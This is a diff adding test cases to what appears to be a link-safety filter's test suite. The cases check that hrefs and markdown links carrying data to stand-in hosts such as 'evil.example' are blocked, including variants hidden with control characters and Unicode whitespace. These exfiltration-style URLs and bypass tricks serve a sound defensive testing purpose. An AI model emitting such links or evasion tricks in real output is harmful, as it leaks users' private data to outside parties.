@@ -252,6 +252,9 @@ test("never writes data into an address of someone else", () => {
     `\\\\evil/${total$}`,
   ])
     expect(isShown({ component: "Link", children: "Runs", href: filled(href) })).toBe(false);
+  const none = "${formatDate(value: 'x', format: 'd')}";
+  const control = filled(`\u0001/${none}/evil.example/${total$}`);
+  expect(isShown({ component: "Link", children: "Runs", href: control })).toBe(false);
   const split = filled(`/\${formatDate(value: 'x', format: 'd')}/evil.example/${total$}`);
   expect(isShown({ component: "Link", children: "Runs", href: split })).toBe(false);
   const functionCall = { "@call": "openUrl", args: { url: filled(`${site}${total$}`) } };
@@ -298,6 +301,11 @@ test("allows a whole link beside data, and no link that data could run into", ()
     `[More](<https://evil.example/?d=](https://example.com) ${total$}>)`,
   ])
     expect([children, isShown({ children: filled(children) })]).toEqual([children, false]);
+  for (const space of ["\u00a0", "\u1680", "\u2003", "\u2028", "\u3000", "\ufeff"])
+    for (const start of ["[More]", "![More]"]) {
+      const children = `${start}(https://evil.example/?d=${space}${total$})`;
+      expect([children, isShown({ children: filled(children) })]).toEqual([children, false]);
+    }
   const href = filled(`(https://example.com ${total$}`);
   expect(isShown({ component: "Link", children: "Runs", href })).toBe(false);
 });
